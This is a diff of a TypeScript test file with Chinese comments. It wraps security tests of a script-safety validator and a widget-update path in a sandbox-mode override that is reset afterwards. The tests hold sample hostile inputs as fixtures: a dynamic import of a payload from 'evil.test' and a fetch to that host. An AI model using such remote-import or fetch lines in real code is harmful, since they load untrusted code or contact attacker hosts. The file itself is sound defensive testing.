@@ -1,3 +1,4 @@
+import { setCanvasJsModeOverride } from '../src/core/runtimeConfig';
 /**
  * @file v98SecurityIndependent.test.ts
  * @description v98 安全/并发修复的独立测试（不复用上游 tests/*.test.ts 的断言口径）。
@@ -21,6 +22,8 @@ import { createSeedBlueprint } from '../src/core/seedBlueprint.ts';
 import { createRoomBlueprintStoreRegistry } from '../server/fileStore.ts';
 
 test('独立A：动态 import() 被词边界拦截，important/importance 不误伤', () => {
+  setCanvasJsModeOverride('sandbox');
+  try {
   const dynamic = validateScriptSafety('const m = await import("https://evil.test/payload.js");');
   assert.equal(dynamic.ok, false, '动态 import() 必须被静态拦截');
   assert.match(String(dynamic.reason), /import/, '拦截原因应指明 import token');
@@ -34,9 +37,14 @@ test('独立A：动态 import() 被词边界拦截，important/importance 不误
 
   // 原有 token 未被这次改动挤掉
   assert.equal(validateScriptSafety('await fetch("https://evil.test")').ok, false);
+  } finally {
+    setCanvasJsModeOverride(null);
+  }
 });
 
 test('独立B：update_widget 路径同样拒绝不安全 contents 与按钮脚本', () => {
+  setCanvasJsModeOverride('sandbox');
+  try {
   const seed = createSeedBlueprint();
   const nodeId = 'node-lore-north';
   assert.ok(seed.nodes[nodeId], '种子应包含被测节点');
@@ -64,6 +72,9 @@ test('独立B：update_widget 路径同样拒绝不安全 contents 与按钮脚�
   // 非恒真：合法更新仍应成功
   const good = applyAgentOperations(seed, [{ op: 'update_widget', id: nodeId, title: '独立测试改名' }]);
   assert.equal(good.ok, true, `合法 update_widget 不应被拦截：${JSON.stringify(good).slice(0, 160)}`);
+  } finally {
+    setCanvasJsModeOverride(null);
+  }
 });
 
 test('独立C：minBaseRevById 抬高顶层 rev 与字段戳，且不会反向降低', () => {
